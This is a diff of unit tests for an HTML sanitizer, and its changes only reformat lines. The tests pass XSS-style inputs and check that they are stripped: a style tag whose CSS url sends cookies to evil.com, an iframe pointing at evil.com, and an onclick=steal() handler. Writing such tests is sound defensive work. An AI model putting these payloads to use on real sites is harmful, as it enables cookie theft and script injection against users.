@@ -59,7 +59,9 @@ describe('Sanitizer Unit Tests', () => {
     });
 
     it('should strip style tags, leaving CSS content as harmless plain text', () => {
-      const result = sanitizeString('<style>body{background:url("https://evil.com/steal?cookie=")}</style>');
+      const result = sanitizeString(
+        '<style>body{background:url("https://evil.com/steal?cookie=")}</style>',
+      );
       expect(result).not.toContain('<style>');
       expect(result).not.toContain('</style>');
       expect(result).toBe('body{background:url("https://evil.com/steal?cookie=")}');
@@ -145,7 +147,10 @@ describe('Sanitizer Unit Tests', () => {
     });
 
     it('should sanitize XSS in notes field', () => {
-      const item: ImportItem = { ...baseItem, notes: '<iframe src="evil.com">Important note</iframe>' };
+      const item: ImportItem = {
+        ...baseItem,
+        notes: '<iframe src="evil.com">Important note</iframe>',
+      };
       const sanitized = sanitizeItem(item);
       expect(sanitized.notes).toBe('Important note');
       expect(sanitized.notes).not.toContain('<iframe');
@@ -227,9 +232,7 @@ describe('Sanitizer Unit Tests', () => {
             tagIds: [],
           },
         ],
-        tags: [
-          { id: 't1', name: '<a onclick=steal()>tag</a>', color: '#000' },
-        ],
+        tags: [{ id: 't1', name: '<a onclick=steal()>tag</a>', color: '#000' }],
         attachments: [],
       };
 
